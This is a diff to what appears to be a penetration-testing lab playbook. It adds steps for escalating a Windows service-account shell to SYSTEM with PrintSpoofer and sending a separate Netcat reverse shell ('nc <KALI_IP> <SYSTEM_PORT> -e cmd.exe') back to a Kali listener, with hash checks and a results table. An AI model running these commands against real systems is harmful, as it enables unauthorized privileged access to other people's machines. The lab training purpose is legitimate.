@@ -1811,6 +1811,8 @@ Fill these blanks before downloading anything:
 | `<HTTP_PORT>` | One unused Kali TCP port allowed by the current lab, such as `8000`. |
 | `<PRINTSPOOFER_FILE>` | `PrintSpoofer64.exe` for a 64-bit OS or `PrintSpoofer32.exe` for a 32-bit OS. |
 | `<PRINTSPOOFER_PATH>` | The full Windows filesystem path where the binary will be stored on the target, including drive, directories and filename, such as `C:\Windows\Temp\PrintSpoofer64.exe`. |
+| `<SYSTEM_PORT>` | A second unused Kali TCP port for the SYSTEM callback. It must differ from the current reverse-shell port. |
+| `<NC_PATH>` | The full target path to a reviewed Windows Netcat binary that exists, supports `-e` and is stored in a path without spaces, such as `C:\Windows\Temp\nc.exe`. |
 
 The helper is not built into Kali or Windows. On Kali, create a dedicated
 directory and download exactly one official v1.0 release matching the target OS.
@@ -1857,8 +1859,7 @@ From a CMD target shell:
 ```
 
 Do not execute the target copy unless its SHA-256 exactly matches the Kali
-value. Run the matching command from the current recovered service-account
-shell:
+value. Use `-i` only from a genuinely interactive local, RDP or console shell:
 
 ```powershell
 & '<PRINTSPOOFER_PATH>' -i -c cmd.exe
@@ -1868,8 +1869,47 @@ shell:
 "<PRINTSPOOFER_PATH>" -i -c cmd.exe
 ```
 
-In the child, run `hostname` and `whoami /all`. Remove
-`<PRINTSPOOFER_PATH>` only if you staged it.
+Do not use `-i` from a basic reverse shell. It attaches the SYSTEM child to the
+current channel, so the original shell and child can both consume commands,
+alternate prompts and keep different working directories.
+
+For a clean callback, first confirm that the exact `<NC_PATH>` exists and that
+the reviewed binary supports `-e`:
+
+```powershell
+Get-Item -LiteralPath '<NC_PATH>' | Select-Object FullName, Length
+(Get-FileHash -LiteralPath '<NC_PATH>' -Algorithm SHA256).Hash
+& '<NC_PATH>' -h
+```
+
+```cmd
+if exist "<NC_PATH>" (echo FOUND) else (echo NOT FOUND)
+%SystemRoot%\System32\certutil.exe -hashfile "<NC_PATH>" SHA256
+"<NC_PATH>" -h
+```
+
+If the file is absent, stop this branch. Do not substitute a guessed path. If it
+exists and its hash matches the reviewed Kali copy, start a second listener on
+Kali:
+
+```bash
+rlwrap nc -lvnp <SYSTEM_PORT>
+```
+
+If `rlwrap` is unavailable, use `nc -lvnp <SYSTEM_PORT>`. From the recovered
+service-account shell, make PrintSpoofer launch Netcat without `-i`:
+
+```powershell
+& '<PRINTSPOOFER_PATH>' -c "<NC_PATH> <KALI_IP> <SYSTEM_PORT> -e cmd.exe"
+```
+
+```cmd
+"<PRINTSPOOFER_PATH>" -c "<NC_PATH> <KALI_IP> <SYSTEM_PORT> -e cmd.exe"
+```
+
+In the new listener, run `hostname` and `whoami /all`. Keep the original and
+SYSTEM channels separate. Remove `<PRINTSPOOFER_PATH>` and `<NC_PATH>` only if
+you staged them.
 
 | Result | Next |
 | --- | --- |
@@ -1877,6 +1917,8 @@ In the child, run `hostname` and `whoami /all`. Remove
 | Controller machine account | **WIN-01**; it is not SYSTEM. |
 | Spooler is not running or the binary architecture does not match | **PAUSE-COVERAGE**. |
 | Downloaded hash differs from the Kali hash | Delete the target copy and transfer it again; do not execute it. |
+| Alternating prompts after `-i` | Stop using the mixed channel and create the separate callback above without `-i`. |
+| Separate callback reports SYSTEM on the assigned host | **WIN-01**. |
 | No changed child | **WIN-02**. |
 | Error | **PAUSE-COVERAGE**. |
 
